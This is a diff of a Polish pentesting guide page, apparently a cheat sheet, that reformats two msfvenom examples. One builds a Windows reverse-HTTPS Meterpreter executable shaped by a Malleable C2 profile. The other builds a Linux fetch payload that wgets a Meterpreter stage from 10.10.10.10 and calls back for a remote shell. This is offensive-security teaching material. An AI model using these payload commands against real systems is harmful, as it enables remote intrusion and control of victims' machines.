@@ -32,8 +32,8 @@ Pokazane tutaj flagi wybierają znaki niedozwolone, format wyjściowy, encoder o
 Metasploit 6.5 dodał opcję `MALLEABLEC2` do staged i stageless reverse HTTP(S) Meterpreter payloads. Profil może zmieniać URI, user agents, nagłówki żądań i odpowiedzi, umiejscowienie connection-ID oraz obsługiwane encodingi/wrappers body. Zarówno wygenerowany payload, jak i jego handler muszą załadować **ten sam lokalny profil**. Początkowe żądanie staged payloadu o Meterpreter stage nie jest kształtowane, dlatego gdy pierwsze żądanie również musi pasować do profilu, preferuj stageless payload, taki jak `windows/x64/meterpreter_reverse_https`.<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 Skonfiguruj odpowiedni handler z identycznym payloadem i profilem:<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ Fetch payloads tworzą polecenie, które powoduje, że dostępne narzędzie celu
 Na przykład wygeneruj polecenie `wget` dla systemu Linux, które pobiera payload x64 Meterpreter z portu 8080 i nawiązuje połączenie zwrotne na porcie 4444:<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 Uruchom **fetch handler** z tymi samymi ustawieniami; hostuje wygenerowany ELF i uruchamia także handler dla udostępnianego payloadu Meterpreter:<sup>[[2]](#references)</sup>
 ```text
